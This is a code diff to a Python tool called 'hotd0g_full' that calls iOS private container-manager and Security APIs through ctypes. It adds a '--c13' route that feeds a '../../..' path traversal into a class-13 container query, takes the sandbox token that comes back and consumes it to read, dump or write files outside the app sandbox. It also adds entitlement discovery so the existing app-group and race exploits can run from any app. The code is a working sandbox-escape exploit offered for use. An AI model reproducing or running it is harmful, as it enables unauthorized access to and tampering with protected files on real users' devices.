@@ -12,7 +12,7 @@ import os
 import sys
 import threading
 
-VERSION = "2.1"
+VERSION = "2.4"
 
 if len(sys.argv) > 1 and sys.argv[1] == "--version":
     print("hotd0g_full v" + VERSION)
@@ -35,6 +35,18 @@ if "--race" in sys.argv[1:]:
     _i = sys.argv.index("--race")
     if _i + 1 < len(sys.argv) and not sys.argv[_i + 1].startswith("--"):
         RACE_TARGET = sys.argv[_i + 1]
+
+GROUP_OVERRIDE = None
+if "--group" in sys.argv[1:]:
+    _i = sys.argv.index("--group")
+    if _i + 1 < len(sys.argv) and not sys.argv[_i + 1].startswith("--"):
+        GROUP_OVERRIDE = sys.argv[_i + 1]
+
+C13_TARGET = None
+if "--c13" in sys.argv[1:]:
+    _i = sys.argv.index("--c13")
+    if _i + 1 < len(sys.argv) and not sys.argv[_i + 1].startswith("--"):
+        C13_TARGET = sys.argv[_i + 1]
 
 c_void = ctypes.c_void_p
 
@@ -714,6 +726,7 @@ def cleanup_duplicates(AP, grp, keep):
     base = os.path.basename(keep.rstrip("/"))
     extras = [nm for nm in matches if nm != base]
     removed = 0
+    parked = 0
     for nm in extras:
         p = AP + "/" + nm
         if os.path.dirname(os.path.normpath(p)) != os.path.normpath(AP):
@@ -721,11 +734,18 @@ def cleanup_duplicates(AP, grp, keep):
         try:
             shutil.rmtree(p)
             removed += 1
-        except Exception as ex:
-            emit("  remove FAIL %s %r" % (nm, ex))
+        except Exception as ex1:
+            dst = AP + "/.hotd0g_trash_" + nm
+            try:
+                if os.path.lexists(dst):
+                    dst = dst + "_%d" % os.getpid()
+                os.rename(p, dst)
+                parked += 1
+            except Exception as ex2:
+                emit("  remove+park FAIL %s %r / %r" % (nm, ex1, ex2))
     leftovers = 0
     for nm in list(os.listdir(AP)):
-        if nm.startswith(".hotd0g_"):
+        if nm.startswith(".hotd0g_") and not nm.startswith(".hotd0g_trash_"):
             p = AP + "/" + nm
             try:
                 if os.path.isdir(p) and not os.path.islink(p):
@@ -735,9 +755,136 @@ def cleanup_duplicates(AP, grp, keep):
                 leftovers += 1
             except OSError:
                 pass
-    emit("CLEANUP: %d duplicate containers removed, %d temp items removed, kept %s" % (
-        removed, leftovers, base))
+    emit("CLEANUP: %d duplicate containers deleted, %d parked as .hotd0g_trash_*, %d temp items removed, kept %s" % (
+        removed, parked, leftovers, base))
 
+
+def app_group_ids():
+    """Read com.apple.security.application-groups from THIS app's entitlements."""
+    out = []
+    try:
+        CF = ctypes.CDLL("/System/Library/Frameworks/CoreFoundation.framework/CoreFoundation")
+        Sec = ctypes.CDLL("/System/Library/Frameworks/Security.framework/Security")
+        CF.CFStringCreateWithCString.restype = c_void
+        CF.CFStringCreateWithCString.argtypes = [c_void, ctypes.c_char_p, ctypes.c_uint32]
+        Sec.SecTaskCreateFromSelf.restype = c_void
+        Sec.SecTaskCreateFromSelf.argtypes = [c_void]
+        Sec.SecTaskCopyValueForEntitlement.restype = c_void
+        Sec.SecTaskCopyValueForEntitlement.argtypes = [c_void, c_void, c_void]
+        key = CF.CFStringCreateWithCString(None, b"com.apple.security.application-groups", 0x08000100)
+        task = Sec.SecTaskCreateFromSelf(None)
+        v = Sec.SecTaskCopyValueForEntitlement(task, key, None) if task else 0
+        if v:
+            try:
+                n = msg(v, "count", ctypes.c_ulong)
+                for i in range(int(n)):
+                    o = msg(v, "objectAtIndex:", c_void, [ctypes.c_ulong], i)
+                    g = cstr(o)
+                    if g:
+                        out.append(g)
+            except Exception:
+                pass
+    except Exception:
+        pass
+    if not out:
+        try:
+            import re
+            NSBundle = objc.objc_getClass(b"NSBundle")
+            mb = msg(NSBundle, "mainBundle", c_void)
+            bp = cstr(msg(mb, "bundlePath", c_void))
+            with open(bp + "/embedded.mobileprovision", "rb") as fh:
+                raw = fh.read()
+            m = re.search(br"<key>com.apple.security.application-groups</key>\s*<array>(.*?)</array>",
+                          raw, re.S)
+            if m:
+                for g in re.findall(br"<string>([^<]+)</string>", m.group(1)):
+                    out.append(g.decode("utf-8", "replace"))
+        except Exception:
+            pass
+    # dedupe, keep order
+    seen = set()
+    uniq = []
+    for g in out:
+        if g not in seen:
+            seen.add(g)
+            uniq.append(g)
+    return uniq
+
+
+def current_bundle_id():
+    try:
+        NSBundle = objc.objc_getClass(b"NSBundle")
+        mb = msg(NSBundle, "mainBundle", c_void)
+        return cstr(msg(mb, "bundleIdentifier", c_void))
+    except Exception:
+        return "?"
+
+
+def chosen_groups():
+    groups = []
+    if GROUP_OVERRIDE:
+        groups.append(GROUP_OVERRIDE)
+    for g in app_group_ids():
+        if g not in groups:
+            groups.append(g)
+    return groups
+
+
+# ================= --c13: no-AppGroup class-13 path traversal =================
+if C13_TARGET:
+    try:
+        CM = ctypes.CDLL("/usr/lib/system/libsystem_containermanager.dylib")
+    except OSError as ex:
+        sys.exit("[!] containermanager: %r" % (ex,))
+    CM.container_query_create.restype = c_void
+    CM.container_query_create.argtypes = []
+    CM.container_query_free.argtypes = [c_void]
+    CM.container_query_set_class.argtypes = [c_void, ctypes.c_uint64]
+    CM.container_query_set_group_identifiers.argtypes = [c_void, c_void]
+    CM.container_query_operation_set_part.argtypes = [c_void, ctypes.c_uint64]
+    CM.container_query_operation_set_flags.argtypes = [c_void, ctypes.c_uint64]
+    CM.container_query_get_single_result.restype = c_void
+    CM.container_query_get_single_result.argtypes = [c_void]
+    CM.container_object_get_path.restype = ctypes.c_char_p
+    CM.container_object_get_path.argtypes = [c_void]
+    CM.container_copy_sandbox_token.restype = c_void
+    CM.container_copy_sandbox_token.argtypes = [c_void]
+    CM.container_query_operation_set_part_domain.argtypes = [c_void, ctypes.c_char_p]
+    CM.container_query_operation_set_part_domain.restype = None
+    libc = ctypes.CDLL("/usr/lib/libSystem.B.dylib")
+    libc.free.argtypes = [c_void]
+
+    q = CM.container_query_create()
+    arr = libxpc.xpc_array_create(None, 0)
+    libxpc.xpc_array_append_value(arr, libxpc.xpc_string_create(b"systemgroup.com.apple.mobilegestaltcache"))
+    CM.container_query_set_class(q, 13)
+    CM.container_query_set_group_identifiers(q, arr)
+    CM.container_query_operation_set_part(q, 3)
+    trav = "../../../../../../../../" + C13_TARGET
+    CM.container_query_operation_set_part_domain(q, trav.encode("utf-8"))
+    CM.container_query_operation_set_flags(q, 0x8000000000)
+    res = CM.container_query_get_single_result(q)
+    log("[*] c13 result:", bool(res))
+    tok = None
+    if res:
+        pp = CM.container_object_get_path(res)
+        if pp:
+            log("[*] c13 path:", pp.decode("utf-8", "replace"))
+        tp = CM.container_copy_sandbox_token(res)
+        if tp:
+            tok = ctypes.string_at(tp).decode("utf-8", "replace")
+            libc.free(tp)
+    if not tok:
+        sys.exit("[-] c13: no token (patched on this iOS, or path not accessible)")
+    h = _consume(tok.encode()) if _consume else -1
+    log("[*] c13 consume handle:", h)
+    if RW:
+        rw_report(C13_TARGET)
+    elif "--dump" in sys.argv[1:]:
+        show_target(C13_TARGET, dump=True)
+    else:
+        show_target(C13_TARGET)
+    sys.exit(0)
 
 # ================= optional route: SystemGroup MobileGestalt (splork) =================
 if "--adv" in sys.argv[1:]:
@@ -791,7 +938,8 @@ if "--adv" in sys.argv[1:]:
         CM.container_query_free(q)
         return path, tok
 
-    groups = ["group.libterm", "group.libtermbin"]
+    groups = chosen_groups()
+    log("[*] bundle=%s  app groups=%s" % (current_bundle_id(), groups))
     chosen = None
     for g in groups:
         path, _ = _query(g, 0, 0x900000001)
@@ -800,7 +948,7 @@ if "--adv" in sys.argv[1:]:
             chosen = (g, path)
             break
     if not chosen:
-        sys.exit("[-] no App Group container found")
+        sys.exit("[-] no App Group container found (app has no com.apple.security.application-groups entitlement?)")
     g, container = chosen
     caches = container + "/Library/Caches"
     backup = caches + ".hotd0g_bak"
@@ -1054,8 +1202,12 @@ if RACE:
         CM.container_query_free(q)
         return path, tok
 
+    groups_here = chosen_groups()
+    log("[*] bundle=%s  app groups=%s" % (current_bundle_id(), groups_here))
+    if not groups_here:
+        sys.exit("[-] no com.apple.security.application-groups entitlement for this app; class-7 AppGroup route needs one")
     chosen = None
-    for grp in ("group.libterm", "group.libtermbin"):
+    for grp in groups_here:
         p, _ = _q(grp, 0, 0x900000001)
         log("[*] race group", grp, "container:", p)
         if p:
@@ -1066,6 +1218,11 @@ if RACE:
     grp, container = chosen
     if CLEAN:
         cleanup_duplicates(AP, grp, container)
+        try:
+            p9, _ = _q(grp, 0, 0x900000001)
+            emit("after cleanup container:", p9)
+        except Exception as ex:
+            emit("after cleanup query FAIL:", repr(ex))
         sys.exit(0)
     backup = AP + "/.hotd0g_swap_backup_" + os.path.basename(container)
     try:
